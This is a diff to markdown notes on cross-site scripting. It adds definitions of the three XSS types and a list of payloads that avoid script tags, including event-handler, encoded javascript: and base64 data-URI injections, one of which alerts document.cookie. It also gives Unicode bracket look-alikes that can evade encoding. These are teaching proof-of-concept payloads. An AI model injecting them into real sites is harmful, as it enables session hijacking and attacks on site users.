@@ -4,11 +4,29 @@ XSS attacks occur when:
 * Data enters a Web app through an untrusted source.
 * The data is sent to a user without being validated.
 
+# Stored, Reflected and DOM XSS
+Stored attacks are those where the injected script is permanently stored on the target servers
+Reflected attacks are those where the injected script is reflected off the web server
+DOM Based XSS is a form of XSS where the entire tainted data flow from source to sink takes place in the browser
 
+
+
+# XSS Payloads without script tags
+```
+<body onload=alert('test1')>
+<b onmouseover=alert('Wufff!')>click me!</b>
+<img src="http://url.to.file.which/not.exist" onerror=alert(document.cookie);>
+<IMG SRC=j&#X41vascript:alert('test2')>
+<META HTTP-EQUIV="refresh"
+CONTENT="0;url=data:text/html;base64,PHNjcmlwdD5hbGVydCgndGVzdDMnKTwvc2NyaXB0Pg">
+```
+
+Characters such as ˂˃, ‹›, ≤≥, ＜＞, may get mapped to <> by a server and then not get encoded as &lt; &gt;
 ```
 data:[mediatype][;base64],data
 
 # XSS via data
+
 data:text/html;base64,PHNjcmlwdD5hbGVydCgiSGVsbG8iKTs8L3NjcmlwdD4=
 
 <object data="data:text/html;base64,PHNjcmlwdD5hbGVydCgiSGVsbG8iKTs8L3NjcmlwdD4="></object>
